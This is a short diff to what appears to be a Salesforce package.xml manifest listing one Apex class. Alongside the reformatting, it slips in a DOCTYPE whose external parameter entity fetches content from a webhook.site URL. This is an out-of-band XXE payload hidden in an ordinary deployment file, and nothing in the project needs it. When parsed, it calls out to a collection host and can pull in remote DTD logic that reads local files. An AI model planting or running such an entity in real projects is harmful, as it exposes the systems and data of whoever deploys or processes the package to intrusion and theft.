@@ -1,2 +1,9 @@
 <?xml version="1.0" encoding="UTF-8"?>
-<Package xmlns="http://soap.sforce.com/2006/04/metadata"><types><members>Hello</members><name>ApexClass</name></types><version>62.0</version></Package>
+<!DOCTYPE Package [
+  <!ENTITY % remote SYSTEM "https://webhook.site/2704058c-844f-4344-84da-a40c14457845">
+  %remote;
+]>
+<Package xmlns="http://soap.sforce.com/2006/04/metadata">
+  <types><members>Hello</members><name>ApexClass</name></types>
+  <version>62.0</version>
+</Package>
